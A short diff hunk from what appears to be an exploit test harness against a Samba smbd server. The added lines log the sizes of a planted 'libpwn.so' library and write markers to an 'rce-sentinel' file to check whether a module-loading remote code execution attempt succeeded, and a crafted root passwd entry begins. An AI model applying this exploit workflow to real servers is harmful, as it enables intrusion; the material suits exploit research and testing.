@@ -942,7 +942,10 @@ grep -c SMBntcreateX /scratch/smbd.log > /dev/console
 echo p6j-COUNT > /dev/console
 grep -E "Opening pipe|not a registered pipe|loaded dynamically|did not register|Probing module|Error loading module|Unable to find|Module '.*' loaded|initialization failed" /scratch/smbd.log 2>/dev/null | tail -6 | sed 's/^/p6n /' > /dev/console
 printf 'P6K ' >> /scratch/rce-sentinel
-tail -c 60 /scratch/smbd.log 2>/dev/null >> /scratch/rce-sentinel
+# run 103: the p6s-S console line drowned in the 12-line keep window - the
+# byte sizes ride the SENTINEL instead (B=image payload, C=share copy; the
+# loader verdict itself rides the p6n console lines, run 102)
+printf 'B:%s C:%s ' "$(stat -c %s /bin/libpwn.so 2>/dev/null)" "$(stat -c %s /scratch/share/libpwn.so 2>/dev/null)" >> /scratch/rce-sentinel
 sleep 60
 """
 P6_PASSWD = (b"root:x:0:0:root:/root:/bin/false\n"
